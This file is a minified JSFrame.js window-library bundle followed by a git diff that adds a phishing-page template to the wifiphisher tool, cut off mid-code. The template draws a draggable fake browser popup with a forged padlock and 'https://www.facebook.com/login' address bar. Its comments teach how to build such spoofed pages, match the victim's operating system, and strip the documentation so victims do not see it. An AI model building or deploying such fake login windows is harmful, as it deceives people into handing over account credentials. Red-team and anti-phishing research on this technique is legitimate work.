e=this;e._timerId=null,e._isRunning=!1,e._timerInterval=0,e._internalCallback=function(){e._timerMethod&&e._timerMethod(e);e._isRunning&&(clearTimeout(e._timerId),e._timerId=setTimeout(e._internalCallback,e._timerInterval))},e._timerMethod=null}return e.prototype.setCallback=function(e){return this._timerMethod=e,this},e.prototype.setIntervalMillis=function(e){return this._timerInterval=e,this},e.prototype.stopTimer=function(){return this._isRunning=!1,this},e.prototype.startTimer=function(){var e=this;return 0<e._timerInterval&&(e._timerId=setTimeout(e._internalCallback,e._timerInterval),e._isRunning=!0),e},e}();e.exports=r},function(e,t,r){r(11),e.exports.getStyle=function(C){return C.showTitleBar=!0,C.showCloseButton=!0,C.titleBarCaptionFontSize="11px",C.titleBarCaptionFontWeight="normal",C.titleBarCaptionLeftMargin=null,C.titleBarCaptionColorDefault="#4d494d",C.titleBarCaptionColorFocused="#4d494d",C.titleBarHeight="26px",C.titleBarColorDefault="#f4f4f4",C.titleBarColorFocused="#f4f4f4",C.titleBarBorderBottomDefault="1px solid #b1aeb1",C.titleBarBorderBottomFocused=C.titleBarBorderBottomDefault,C.frameBorderRadius="6px",C.frameBorderWidthDefault="1px",C.frameBorderWidthFocused="1px",C.frameBorderColorDefault="#acacac",C.frameBorderColorFocused="#acacac",C.frameBorderStyle="solid",C.frameBoxShadow="0px 0px 20px rgba(0, 0, 0, 0.3)",C.frameBackgroundColor="transparent",C.frameComponents=new Array,C.getTitleBarStyle=function(){return C.focusedFrameOnly?{titleBarClassNameDefault:"jsframe-preset-style-yosemite-focused",titleBarClassNameFocused:"jsframe-preset-style-yosemite-focused"}:{titleBarClassNameDefault:"jsframe-preset-style-yosemite-default",titleBarClassNameFocused:"jsframe-preset-style-yosemite-focused"}},C.onInitialize=function(){var e=C.getPartsBuilder(),t="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAgAAAAICAYAAADED76LAAAAGXRFWHRTb2Z0d2FyZQBBZG9iZSBJbWFnZVJlYWR5ccllPAAAADxJREFUeNpiYEACyhKiU0AYWYyJARX4QDFOBRiAEWokTJc0lH4KpbcQNIEBzZEPQJgkN7Cg8begKwAIMAC1EQhm4CX95QAAAABJRU5ErkJggg==",r="margin:0px;padding:0px;width:6px;height:6px",o=document.createElement("img");o.src=t,o.setAttribute("style",r);var n=document.createElement("img");n.src=t,n.setAttribute("style",r);var a=document.createElement("img");a.src="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAgAAAAICAYAAADED76LAAAAGXRFWHRTb2Z0d2FyZQBBZG9iZSBJbWFnZVJlYWR5ccllPAAAAChJREFUeNpi/P//PwM+wMRAABBUwKIiKTYFSPvgkN9C0ARG2jsSIMAAWWAH8lrycVkAAAAASUVORK5CYII=",a.setAttribute("style",r);var i=document.createElement("img");i.src="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAgAAAAICAYAAADED76LAAAAGXRFWHRTb2Z0d2FyZQBBZG9iZSBJbWFnZVJlYWR5ccllPAAAAFdJREFUeNpi/P//PwNeAFKgLCF6AIjnwMRAbJAYSI4FKnYHiJOBgjA1yUA8F24Ckq7/UDwHJsfEQACwwHSjGIuwLgXmBhWQ5N0Xr1OgGmBiDIyEvAkQYAB60iRIRtfWzQAAAABJRU5ErkJggg==",i.setAttribute("style",r);var l=document.createElement("img");l.src="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAAGXRFWHRTb2Z0d2FyZQBBZG9iZSBJbWFnZVJlYWR5ccllPAAAABBJREFUeNpi+P//PwNAgAEACPwC/tuiTRYAAAAASUVORK5CYII=",l.setAttribute("style","margin:0px;padding:0px;width:6px;height:6px");var s=e.buildTextButtonAppearance();s.size=8,s.borderRadius=4,s.borderWidth=1,s.borderColorDefault="#c6c6c6",s.borderColorFocused="#fc615c",s.borderColorHovered=s.borderColorFocused,s.borderColorPressed="#e64842",s.borderStyleDefault="solid",s.borderStyleFocused=s.borderStyleDefault,s.borderStyleHovered=s.borderStyleDefault,s.borderStylePressed=s.borderStyleDefault,s.backgroundColorDefault="#d0d0d0",s.backgroundColorFocused="#fc615c",s.backgroundColorHovered=s.backgroundColorFocused,s.backgroundColorPressed=s.backgroundColorDefault,s.imageDefault=l,s.imageHovered=i,s.imagePressed=i,s.imageFocused=l;var d=e.buildButton(s),u=8,p=-18,m="LEFT_TOP";C.addFrameComponent("closeButton",d,u,p,m);var c=e.buildTextButtonAppearance();c.size=8,c.borderRadius=4,c.borderWidth=1,c.borderColorDefault="#c6c6c6",c.borderColorFocused="#fdbe40",c.borderColorHovered=c.borderColorFocused,c.borderColorPressed="#e1a12d",c.borderStyleDefault="solid",c.borderStyleFocused=c.borderStyleDefault,c.borderStyleHovered=c.borderStyleDefault,c.borderStylePressed=c.borderStyleDefault,c.backgroundColorDefault="#d0d0d0",c.backgroundColorFocused="#fdbe40",c.backgroundColorHovered=c.backgroundColorFocused,c.backgroundColorPressed=c.backgroundColorDefault,c.imageDefault=l,c.imageHovered=a,c.imagePressed=a,c.imageFocused=l;var h=e.buildButton(c),f=e.buildButton(c);f.style.display="none",u=24,p=-18,m="LEFT_TOP",C.addFrameComponent("minimizeButton",h,u,p,m),C.addFrameComponent("deminimizeButton",f,u,p,m);var y=e.buildTextButtonAppearance();y.size=8,y.borderRadius=4,y.borderWidth=1,y.borderColorDefault="#c6c6c6",y.borderColorFocused="#34ca49",y.borderColorHovered=y.borderColorFocused,y.borderColorPressed="#00af38",y.borderStyleDefault="solid",y.borderStyleFocused=y.borderStyleDefault,y.borderStyleHovered=y.borderStyleDefault,y.borderStylePressed=y.borderStyleDefault,y.backgroundColorDefault="#d0d0d0",y.backgroundColorFocused="#34ca49",y.backgroundColorHovered=y.backgroundColorFocused,y.backgroundColorPressed=y.backgroundColorDefault,y.caption=null,y.imageDefault=l,y.imageHovered=o,y.imagePressed=o,y.imageFocused=l;var b=e.buildButton(y),g=e.buildButton(y);g.style.display="none",u=40,p=-18,m="LEFT_TOP",C.addFrameComponent("zoomButton",b,u,p,m),C.addFrameComponent("dezoomButton",g,u,p,m)},C}},function(e,t,r){var o=r(12);"string"==typeof o&&(o=[[e.i,o,""]]);var n={hmr:!0,transform:void 0,insertInto:void 0};r(1)(o,n);o.locals&&(e.exports=o.locals)},function(e,t,r){(e.exports=r(0)(!1)).push([e.i,"/**\n * JSFrame Examples\n *\n * Copyright 2007-2017 Tom Misawa, riversun.org@gmail.com\n * Copyright 2007-2017 web2driver.com*/\n\n.jsframe-preset-style-yosemite-default {\n    background: -webkit-gradient(linear, left top, left bottom, color-stop(0.0, #f5f5f5, color-stop(1.0, #f8f7f2)));\n    background: -webkit-linear-gradient(top, #f5f5f5, #f8f7f2);\n    background: -moz-linear-gradient(top, #f5f5f5, #f8f7f2);\n    background: linear-gradient(top, #f5f5f5, #f8f7f2);\n    border-top-left-radius: 6px;\n    border-top-right-radius: 6px;\n}\n\n.jsframe-preset-style-yosemite-focused {\n    /* (c)2015 Johannes Jakob\n       Made with <3 in Germany */\n    background: -webkit-gradient(linear, left top, left bottom, color-stop(0.0, #ebebeb, color-stop(1.0, #d5d5d5)));\n    background: -webkit-linear-gradient(top, #ebebeb, #d5d5d5);\n    background: -moz-linear-gradient(top, #ebebeb, #d5d5d5);\n    background: linear-gradient(top, #ebebeb, #d5d5d5);\n    border-top-left-radius: 6px;\n    border-top-right-radius: 6px;\n}\n",""])},function(e,t,r){r(14),e.exports.getStyle=function(h){return h.showTitleBar=!0,h.showCloseButton=!0,h.titleBarCaptionFontSize="12px",h.titleBarCaptionFontWeight="normal",h.titleBarCaptionLeftMargin="10px",h.titleBarCaptionColorDefault="#9b9a9b",h.titleBarCaptionColorFocused="#4d494d",h.titleBarHeight="30px",h.titleBarColorDefault="white",h.titleBarColorFocused="white",h.titleBarBorderBottomDefault="solid 1px #aaaaaa",h.titleBarBorderBottomFocused="solid 1px #1883d7",h.frameBorderRadius="0px",h.frameBorderWidthDefault="1px",h.frameBorderWidthFocused="1px",h.frameBorderColorDefault="#aaaaaa",h.frameBorderColorFocused="#1883d7",h.frameBorderStyle="solid",h.frameBoxShadow=null,h.frameBackgroundColor="transparent",h.frameComponents=new Array,h.frameHeightAdjust=0,h.getTitleBarStyle=function(){return h.focusedFrameOnly?{titleBarClassNameDefault:"jsframe-preset-style-redstone-focused",titleBarClassNameFocused:"jsframe-preset-style-redstone-focused"}:{titleBarClassNameDefault:"jsframe-preset-style-redstone-default",titleBarClassNameFocused:"jsframe-preset-style-redstone-focused"}},h.onInitialize=function(){var e=h.getPartsBuilder(),t=e.buildTextButtonAppearance();t.width=45,t.height=28,t.borderRadius=0,t.borderWidth=0,t.borderColorDefault="#c6c6c6",t.borderColorFocused="#fc615c",t.borderColorHovered=t.borderColorFocused,t.borderColorPressed="#e64842",t.borderStyleDefault="solid",t.borderStyleFocused=t.borderStyleDefault,t.borderStyleHovered=t.borderStyleDefault,t.borderStylePressed=t.borderStyleDefault,t.backgroundColorDefault="white",t.backgroundColorFocused="white",t.backgroundColorHovered="#e81123",t.backgroundColorPressed="#f1707a",t.caption="╳",t.captionColorDefault="#9b9a9b",t.captionColorFocused="black",t.captionColorHovered="white",t.captionColorPressed="white",t.captionShiftYpx=1,t.captionFontRatio=.6;var r=e.buildTextButton(t),o=0,n=-parseInt(h.titleBarHeight),a="RIGHT_TOP";h.addFrameComponent("closeButton",r,o,n,a);var i=e.buildTextButtonAppearance();i.width=45,i.height=28,i.borderRadius=0,i.borderWidth=0,i.borderColorDefault="#c6c6c6",i.borderColorFocused="#fc615c",i.borderColorHovered=i.borderColorFocused,i.borderColorPressed="#e64842",i.borderStyleDefault="solid",i.borderStyleFocused=i.borderStyleDefault,i.borderStyleHovered=i.borderStyleDefault,i.borderStylePressed=i.borderStyleDefault,i.backgroundColorDefault="white",i.backgroundColorFocused="white",i.backgroundColorHovered="#e5e5e5",i.backgroundColorPressed="#cccccc",i.caption="☐",i.captionColorDefault="#9b9a9b",i.captionColorFocused="black",i.captionColorHovered="black",i.captionColorPressed="black",i.captionShiftYpx=1,i.captionFontRatio=.55;var l=e.buildTextButton(i);o=-46,n=-parseInt(h.titleBarHeight),a="RIGHT_TOP",h.addFrameComponent("maximizeButton",l,o,n,a);var s=e.buildTextButtonAppearance();s.width=45,s.height=28,s.borderRadius=0,s.borderWidth=0,s.borderColorDefault="#c6c6c6",s.borderColorFocused="#fc615c",s.borderColorHovered=s.borderColorFocused,s.borderColorPressed="#e64842",s.borderStyleDefault="solid",s.borderStyleFocused=s.borderStyleDefault,s.borderStyleHovered=s.borderStyleDefault,s.borderStylePressed=s.borderStyleDefault,s.backgroundColorDefault="white",s.backgroundColorFocused="white",s.backgroundColorHovered="#e5e5e5",s.backgroundColorPressed="#cccccc",s.caption="＿",s.captionColorDefault="#9b9a9b",s.captionColorFocused="black",s.captionColorHovered="black",s.captionColorPressed="black",s.captionShiftYpx=-2,s.captionFontRatio=.3;var d=e.buildTextButton(s);o=-92,n=-parseInt(h.titleBarHeight),a="RIGHT_TOP",h.addFrameComponent("minimizeButton",d,o,n,a);var u=e.buildTextButtonAppearance();u.width=45,u.height=28,u.borderRadius=0,u.borderWidth=0,u.borderColorDefault="#c6c6c6",u.borderColorFocused="#fc615c",u.borderColorHovered=u.borderColorFocused,u.borderColorPressed="#e64842",u.borderStyleDefault="solid",u.borderStyleFocused=u.borderStyleDefault,u.borderStyleHovered=u.borderStyleDefault,u.borderStylePressed=u.borderStyleDefault,u.backgroundColorDefault="white",u.backgroundColorFocused="white",u.backgroundColorHovered="#e5e5e5",u.backgroundColorPressed="#cccccc",u.caption="▣",u.captionColorDefault="#9b9a9b",u.captionColorFocused="black",u.captionColorHovered="black",u.captionColorPressed="black",u.captionShiftYpx=1,u.captionFontRatio=.6;var p=e.buildTextButton(u);o=-92,n=-parseInt(h.titleBarHeight),a="RIGHT_TOP",p.style.display="none",h.addFrameComponent("deminimizeButton",p,o,n,a);var m=e.buildTextButtonAppearance();m.width=45,m.height=28,m.borderRadius=0,m.borderWidth=0,m.borderColorDefault="#c6c6c6",m.borderColorFocused="#fc615c",m.borderColorHovered=m.borderColorFocused,m.borderColorPressed="#e64842",m.borderStyleDefault="solid",m.borderStyleFocused=m.borderStyleDefault,m.borderStyleHovered=m.borderStyleDefault,m.borderStylePressed=m.borderStyleDefault,m.backgroundColorDefault="white",m.backgroundColorFocused="white",m.backgroundColorHovered="#e5e5e5",m.backgroundColorPressed="#cccccc",m.caption="❏",m.captionColorDefault="#9b9a9b",m.captionColorFocused="black",m.captionColorHovered="black",m.captionColorPressed="black",m.captionShiftYpx=1,m.captionFontRatio=.55;var c=e.buildTextButton(m);o=-46,n=-parseInt(h.titleBarHeight),a="RIGHT_TOP",c.style.display="none",h.addFrameComponent("restoreButton",c,o,n,a)},h}},function(e,t,r){var o=r(15);"string"==typeof o&&(o=[[e.i,o,""]]);var n={hmr:!0,transform:void 0,insertInto:void 0};r(1)(o,n);o.locals&&(e.exports=o.locals)},function(e,t,r){(e.exports=r(0)(!1)).push([e.i,".jsframe-preset-style-redstone-default {\n    background: white;\n    border-top-left-radius: 0px;\n    border-top-right-radius: 0px;\n}\n\n.jsframe-preset-style-redstone-focused {\n    background: white;\n    border-top-left-radius: 0px;\n    border-top-right-radius: 0px;\n}\n",""])},function(e,t,r){r(17),e.exports.getStyle=function(n){return n.showTitleBar=!1,n.showCloseButton=!0,n.titleBarCaptionFontSize="12px",n.titleBarCaptionFontWeight="normal",n.titleBarCaptionLeftMargin="10px",n.titleBarCaptionColorDefault="#4d494d",n.titleBarCaptionColorFocused="#4d494d",n.titleBarHeight="5px",n.titleBarColorDefault="white",n.titleBarColorFocused="white",n.titleBarBorderBottomDefault=null,n.titleBarBorderBottomFocused=null,n.frameBorderRadius="6px",n.frameBorderWidthDefault="1px",n.frameBorderWidthFocused="1px",n.frameBorderColorDefault="#aaaaaa",n.frameBorderColorFocused="#aaaaaa",n.frameBorderStyle="solid",n.frameBoxShadow="2px 2px 5px  rgba(0, 0, 0, 0.5)",n.frameBackgroundColor="white",n.frameComponents=new Array,n.frameHeightAdjust=2,n.getTitleBarStyle=function(){return n.focusedFrameOnly?{titleBarClassNameDefault:"jsframe-preset-style-popup-focused",titleBarClassNameFocused:"jsframe-preset-style-popup-focused"}:{titleBarClassNameDefault:"jsframe-preset-style-popup-default",titleBarClassNameFocused:"jsframe-preset-style-popup-focused"}},n.onInitialize=function(){var e=n.getPartsBuilder(),t=e.buildTextButtonAppearance();t.width=20,t.height=20,t.borderRadius=10,t.borderWidth=1,t.borderColorDefault="#cccccc",t.borderColorFocused="#cccccc",t.borderColorHovered="#dddddd",t.borderColorPressed="#eeeeee",t.borderStyleDefault="solid",t.borderStyleFocused=t.borderStyleDefault,t.borderStyleHovered=t.borderStyleDefault,t.borderStylePressed=t.borderStyleDefault,t.backgroundColorDefault="white",t.backgroundColorFocused="white",t.backgroundColorHovered="#eeeeee",t.backgroundColorPressed="#dddddd",t.backgroundBoxShadow="2px 2px 5px  rgba(0, 0, 0, 0.5)",t.caption="✖",t.captionColorDefault="black",t.captionColorFocused="black",t.captionColorHovered="white",t.captionColorPressed="white",t.captionShiftYpx=1,t.captionFontRatio=.6;var r=e.buildTextButton(t),o=-6-parseInt(n.titleBarHeight);n.addFrameComponent("closeButton",r,10,o,"RIGHT_TOP")},n}},function(e,t,r){var o=r(18);"string"==typeof o&&(o=[[e.i,o,""]]);var n={hmr:!0,transform:void 0,insertInto:void 0};r(1)(o,n);o.locals&&(e.exports=o.locals)},function(e,t,r){(e.exports=r(0)(!1)).push([e.i,".jsframe-preset-style-popup-default {\n    background: white;\n    border-top-left-radius: 0px;\n    border-top-right-radius: 0px;\n}\n\n.jsframe-preset-style-popup-focused {\n    background: white;\n    border-top-left-radius: 0px;\n    border-top-right-radius: 0px;\n}\n",""])},function(e,t){e.exports.getStyle=function(o){return o.showTitleBar=!1,o.showCloseButton=!0,o.titleBarCaptionFontSize="0px",o.titleBarCaptionFontWeight="normal",o.titleBarCaptionLeftMargin="0px",o.titleBarCaptionColorDefault="transparent",o.titleBarCaptionColorFocused="transparent",o.titleBarHeight="0px",o.titleBarColorDefault="transparent",o.titleBarColorFocused="transparent",o.titleBarBorderBottomDefault=null,o.titleBarBorderBottomFocused=null,o.frameBorderRadius="10px",o.frameBorderWidthDefault="0px",o.frameBorderWidthFocused="0px",o.frameBorderColorDefault="transparent",o.frameBorderColorFocused="transparent",o.frameBorderStyle="solid",o.frameBoxShadow="2px 2px 15px  rgba(0, 0, 0, 0.5)",o.frameBackgroundColor="transparent",o.frameComponents=[],o.frameHeightAdjust=2,o.captionClor="darkgray",o.pullUpDisabled=!1,o.getTitleBarStyle=function(){return o.focusedFrameOnly,{titleBarClassNameDefault:" ",titleBarClassNameFocused:" "}},o.onInitialize=function(){var e=o.getPartsBuilder(),t=e.buildTextButtonAppearance();t.width=20,t.height=20,t.borderRadius=10,t.borderWidth=0,t.borderColorDefault="#cccccc",t.borderColorFocused="#cccccc",t.borderColorHovered="#dddddd",t.borderColorPressed="#eeeeee",t.borderStyleDefault="solid",t.borderStyleFocused=t.borderStyleDefault,t.borderStyleHovered=t.borderStyleDefault,t.borderStylePressed=t.borderStyleDefault,t.backgroundColorDefault="transparent",t.backgroundColorFocused="transparent",t.backgroundColorHovered="transparent",t.backgroundColorPressed="transparent",t.backgroundBoxShadow=null,t.caption="✖",t.captionColorDefault=o.captionClor,t.captionColorFocused=o.captionClor,t.captionColorHovered=o.captionClor,t.captionColorPressed=o.captionClor,t.captionShiftYpx=1,t.captionFontRatio=.6;var r=e.buildTextButton(t);o.addFrameComponent("closeButton",r,-6,3,"RIGHT_TOP")},o}},function(e,t,r){r(21);var n=r(23);function a(e,t,r){var o,n=e.getPartsBuilder(),a=0;for(var i in o=r?t.titleBar.buttonsOnLeft:t.titleBar.buttons){var l=o[i],s=n.buildTextButtonAppearance();s.fa=l.fa,s.width=t.titleBar.buttonWidth,s.height=t.titleBar.buttonHeight,s.borderRadius=0,s.borderWidth=0,s.borderColorDefault="#c6c6c6",s.borderColorFocused="#fc615c",s.borderColorHovered=s.borderColorFocused,s.borderColorPressed="#e64842",s.borderStyleDefault="solid",s.borderStyleFocused=s.borderStyleDefault,s.borderStyleHovered=s.borderStyleDefault,s.borderStylePressed=s.borderStyleDefault,s.backgroundColorDefault="transparent",s.backgroundColorFocused="transparent",s.backgroundColorHovered="transparent",s.backgroundColorPressed="transparent";var d=y(t.titleBar.buttonColor);s.captionColorDefault=t.titleBar.buttonColor,s.captionColorFocused=t.titleBar.buttonColor,s.captionColorHovered=d.hovered,s.captionColorPressed=d.pressed,s.captionShiftYpx=0,s.captionFontRatio=1;var u=n.buildTextButton(s);l.visible?u.style.display="flex":(r?a-=t.titleBar.buttonWidth:a+=t.titleBar.buttonWidth,u.style.display="none");var p,m,c=parseInt(e.titleBarHeight),h=a,f=-c+(c-s.height)/2;p=r?"LEFT_TOP":"RIGHT_TOP",l.childMenuHTML&&((m=document.createElement("div")).id=l.name+"_child_menu",m.innerHTML=l.childMenuHTML,m.style.position="absolute",m.style.width=(l.childMenuWidth?l.childMenuWidth:200)+"px",m.style.top=parseInt(u.style.top,10)+parseInt(u.style.height,10)/2+c/2+"px",m.style.left=u.style.left,m.style.display="none",u.appendChild(m)),e.addFrameComponent(l.name,u,h,f,p,{childMenu:m}),a+=r?t.titleBar.buttonWidth:-t.titleBar.buttonWidth}}function y(e){var t=document.createElement("canvas");t.height=1,t.width=1;var r=t.getContext("2d");r.fillStyle=e,r.fillRect(0,0,1,1);var o=r.getImageData(0,0,1,1).data,n=o[0],a=o[1],i=o[2],l=o[3]/255,s=.85*l;return{src:"rgb("+n+","+a+","+i+","+s+")",hovered:"rgb("+n+","+a+","+i+","+s+")",pressed:"rgb("+n+","+a+","+i+","+.75*l+")"}}e.exports.getStyle=function(e,t){var r={border:{color:"transparent",width:0,radius:6},control:{maximizeWithoutTitleBar:!1,restoreKey:"Escape"},titleBar:{color:"white",background:"black",leftMargin:20,height:30,fontSize:12,buttonWidth:36,buttonHeight:16,buttonColor:"white",buttons:[{fa:"fas fa-times",name:"closeButton",visible:!0},{fa:"far fa-window-maximize",name:"maximizeButton",visible:!0},{fa:"far fa-window-restore",name:"restoreButton",visible:!1},{fa:"far fa-window-minimize",name:"minimizeButton",visible:!0},{fa:"fas fa-caret-up",name:"deminimizeButton",visible:!1}],buttonsOnLeft:[]}},o=r;return t&&n.objectAssign(r,t),e.showTitleBar=!0,e.showCloseButton=!0,e.titleBarCaptionFontSize=o.titleBar.fontSize+"px",e.titleBarCaptionFontWeight="normal",e.titleBarCaptionLeftMargin=o.titleBar.leftMargin+"px",e.titleBarCaptionColorDefault=o.titleBar.color,e.titleBarCaptionColorFocused=o.titleBar.color,e.titleBarCaptionTextShadow=null,e.titleBarCaptionTextAlign="left",e.titleBarHeight=o.titleBar.height+"px",e.titleBarColorDefault=o.titleBar.background,e.titleBarColorFocused=o.titleBar.background,e.titleBarBorderBottomDefault="solid 0px #aaaaaa",e.titleBarBorderBottomFocused="solid 0px #1883d7",e.frameBorderRadius=o.border.radius+"px",e.frameBorderWidthDefault=o.border.width+"px",e.frameBorderWidthFocused=o.border.width+"px",e.frameBorderColorDefault=o.border.color,e.frameBorderColorFocused=o.border.color,e.frameBorderStyle="solid",e.frameBoxShadow=o.border.shadow,e.frameBackgroundColor="transparent",e.frameComponents=new Array,e.frameHeightAdjust=0,e.getTitleBarStyle=function(){return e.focusedFrameOnly,{titleBarClassNameDefault:" ",titleBarClassNameFocused:" "}},e.onInitialize=function(){a(e,o,!1),a(e,o,!0)},e}},function(e,t,r){var o=r(22);"string"==typeof o&&(o=[[e.i,o,""]]);var n={hmr:!0,transform:void 0,insertInto:void 0};r(1)(o,n);o.locals&&(e.exports=o.locals)},function(e,t,r){(e.exports=r(0)(!1)).push([e.i,".jsframe-preset-style-material-default {\n    background: black;\n    border-top-left-radius: 6px;\n    border-top-right-radius: 6px;\n}\n\n.jsframe-preset-style-material-focused {\n    background: black;\n    border-top-left-radius: 36px;\n    border-top-right-radius: 36px;\n}\n",""])},function(e,t){var r="function"==typeof Symbol&&"symbol"==typeof Symbol.iterator?function(e){return typeof e}:function(e){return e&&"function"==typeof Symbol&&e.constructor===Symbol&&e!==Symbol.prototype?"symbol":typeof e};function l(e,t,r){return t in e?Object.defineProperty(e,t,{value:r,enumerable:!0,configurable:!0,writable:!0}):e[t]=r,e}function s(e){return e&&"object"===(void 0===e?"undefined":r(e))&&!Array.isArray(e)}e.exports.objectAssign=function e(t){for(var r=arguments.length,o=Array(1<r?r-1:0),n=1;n<r;n++)o[n-1]=arguments[n];if(!o.length)return t;var a=o.shift();if(s(t)&&s(a))for(var i in a)s(a[i])?(t[i]||Object.assign(t,l({},i,{})),e(t[i],a[i])):Object.assign(t,l({},i,a[i]));return e.apply(void 0,[t].concat(o))}}])});
+diff --git a/wifiphisher/data/phishing-pages/oauth-login/html/static/ssl.png b/wifiphisher/data/phishing-pages/oauth-login/html/static/ssl.png
+new file mode 100644
+index 00000000..e2c74c75
+Binary files /dev/null and b/wifiphisher/data/phishing-pages/oauth-login/html/static/ssl.png differ
+diff --git a/wifiphisher/data/phishing-pages/oauth-login/html/template.html b/wifiphisher/data/phishing-pages/oauth-login/html/template.html
+new file mode 100644
+index 00000000..6fb9dd35
+--- /dev/null
++++ b/wifiphisher/data/phishing-pages/oauth-login/html/template.html
+@@ -0,0 +1,279 @@
++<!DOCTYPE html>
++<html>
++<meta charset="utf-8">
++<head>
++<!--This is an empty template with the address bar only (SSL Bar). It's for the people who want to add their own custom page using the popup-->
++    <title>JS popup template</title>
++    <meta name="description" content="JS popup tempalte.">
++<style>
++body {
++  margin: 0;
++  font-family: Arial, Helvetica, sans-serif;
++  line-height: 1.28;
++  display:flex; 
++  flex-direction:column;
++  background-color: white;
++  -moz-user-select: none;
++  -webkit-user-select: none;
++  -ms-user-select:none; 
++  user-select:none;
++  -o-user-select:none;
++  overflow: hidden;
++}
++.wrapper {
++	text-align: center;
++	top: 50%;
++	position: absolute;
++	left: 50%;
++}
++
++</style>
++</head>
++
++<body>
++  <script src="static/js/jsframe.js"></script>
++
++<div class="wrapper">
++<button type="button" onclick="start()">JS POPUP</button>
++
++      </div>
++
++<script>
++/*Please notice that there are two ways for adding a custom page in the JS popup. Either using innerHTML or iframe.
++
++At the momment I'm using innerHTML, Which mean adding the popup page code within the page who will show the popup (More explanation and details bellow).
++
++And the second methode is using iframe which means that the popup will show an external HTML file inside it.
++
++I tried to give a detailled Q&A to respond for all the question that the user can ask.
++
++----------------------------------------------------------------------------------
++The questions will cover the differnece between iframe and innerHTML and popup settings.
++
++So the easy one to use is it iframe or innerHTML?
++
++iframe (under certain conditions).
++
++The most efficient one to use ?
++
++Definetly innerHTML.
++
++Why to use iframe?
++
++It does not affect the main html page who will show the popup because in some situations when using innerHTML you'll have some conflicts with the page especially in the CSS. But iframe does not have this issue.
++
++Cons of iframe ?
++
++Lagging when dragging the popup especially when you drag it vertically.
++
++Why to use innerHTML ?
++
++No issue when dragging the popup.
++
++Cons of innerHTML ?
++
++Hard to modify for some unexpericend users.
++
++And like I mentioned before iframe will not have conflicts in the CSS or the html code with the page who'll show the popup but innerHTML will definitely do.
++
++
++Why then you're not using iframe if it's easy to use ?
++
++Yeah using iframe it's dead simple when creating the code but you'll have a issue which I already mentioned before (The vertical drag lagging does exists but not always and it will happen even in high specs devices). 
++
++
++When to use iframe? 
++
++iframe is recommended to be used only if the popup will be blocked in its place (unmovable).
++
++Things to know about using iframe ?
++
++To use iframe you need to call an external html file with his CSS (CSS can be external "style.css" or internal "<style></style>" and both of them will work with iframe).  
++
++
++Which one of them it's recommended to be used ?
++
++Bottom line using iframe is easy to code and easy to use but it will always have a dragging issue.
++
++And innerHTML will not have a problem when dragging the popup but it's complicated to use.
++
++So the recommended one to use is innerHTML because basically we want to drag the popup and this is the whole reason why we even created this phishing scenario.
++
++
++How to use iframe ?
++
++
++To use iframe you need to call an html file with his CSS (CSS can be either external "style.css" or internal "<style></style>" and both of them will work).  
++
++
++To use iframe replace "html: HT" in the popup settings with: "url: location-of-your-html-file.html", And Don't add "" in the popup settings I used them only to show you the parts that I'm talking about.
++
++
++==============================================================================================================
++
++Even though that using innerHTML is the best choice there are some obligations needs to be satisfied before the popup works :
++
++When to use innerHTML ?
++
++Almost in every situation.
++
++When I can't use innerHTML ?
++
++If you have some unfixable conflicts between the main page code and the popup code.
++
++
++How to use CSS for innerHTML ?
++
++
++Unlike iframe, innerHTML needs the CSS to be within the page who contains the popup (The CSS should be added with the CSS of the main page that contains the popup).
++
++
++Why not to use a whole style.css file with some other name only for the popup to avoid conflicts with the page containg the popup and call it separately?
++
++Sometimes if you're using a stylesheet like this: <link rel="stylesheet" href="static/css/style.css"> and you're calling it for innerHTML it may not work, and we don't want to take any risk that's why it's always recommended that the css of innerHTML to be with the main css of the html page who'll show the popup.
++ 
++How to use innerHTML ?
++
++
++First, you need to call the page as a constant and adding in the first of each new line ' and on the last of the line ' +  but in the last line you shouldn't add the + .
++
++And Do not add the tags <html> </html> and <head> </head> and <body></body> Plus the code of the popup should start after the <body> tag directly without the <body> tag itself.
++
++The CSS of innerHTML page should be included with the CSS of the page who will show the popup.
++
++If you didn't understand how to use the popup in some part take a look at login.html and see if you could understand better.
++
++===================================================================
++
++Things to know about the popup.
++
++For the apperance of the popup there are two choices either Mac-OS or Windows.
++
++For Mac-OS change the apperance tag with "yosemite" and for the Windows apperance change the tag with "redstone"
++
++if you want the popup to automatically show the appareance based on thier OS take a look about the methode I'm using in login.html file, But I'll explain it here.
++
++First I'm using a JS script reading the user agent header and will do a certain task if the conditions are satisified. in other words:
++
++you need to create two JS functions the first is for the Windows OS and we'll call it eg. function_windows() and the Second one for Mac-OS and we'll call it eg. function_macos() and then if the OS deicovery script found that the connected user is on Windows then script will start function_windows() and if he using Mac-OS then he'll start function_macos()
++
++And like I said before if you're using innerHTML then the code should be called inside a constant so there is a play here. We can set the constant before both functions but inside the JS script so that will give us one constant which gonna work with both functions, in other words we can that will give us a page who gonna work with both OSs and we're doing this to avoid repeating the page in each OS fucntion and we can do a page for each OS so it can be two pages or even more if there more than two fucntions.
++
++
++And remove all this Documentation once you've created your page because obviously we don't want the connected user to read this.
++
++The source of the used JS library : https://github.com/riversun/JSFrame.js
++For further information about using the JS popup check : https://github.com/riversun/JSFrame.js
++*/
++
++
++    function start() {
++        const jsFrame = new JSFrame();		
++	const HT =  '<div id="navwrapper">' +
++'<table border="1" style="width: 100%; border-collapse: collapse; background-color: #fdfdfd;">' +
++'<tbody>' +
++'<tr style="height: 10px;">' +
++'<td style="width: 100%; height: 10px;"><img src="ssl.png" alt="" width="16" height="16" /><span style="color: black; font-size:17px">https://www.facebook.com/login</span></td>' +
++'</tr>' +
++'</tbody>' +
++'</table>' +
++'</tbody>' +
++'</table>' +
++'</form>'	
++		const frames = [];
++
++        for (let i = 0; i < 1; i++) {
++            const frame = jsFrame.create({
++                name: `Win${i}`,
++                title: `Popup`,
++                left: 20 , top: 50, width: 920, height: 423,
++				minWidth: 800, minHeight: 400,
++                appearanceName: 'yosemite',
++				smoothResizeOnIframe:true,
++                style: {
++                    overflow: 'hidden'
++                },
++                html: HT
++            }).show();
++			
++
++                frame.showFrameComponent('minimizeButton');
++                frame.showFrameComponent('zoomButton');
++                frame.setMovable(true);
++                frame.setResizable(true);
++
++
++            frame.setControl({
++                styleDisplay:'inline',
++                maximizeButton: 'zoomButton',
++                demaximizeButton: 'dezoomButton',
++                minimizeButton: 'minimizeButton',
++                deminimizeButton: 'deminimizeButton',
++                hideButton: 'closeButton',
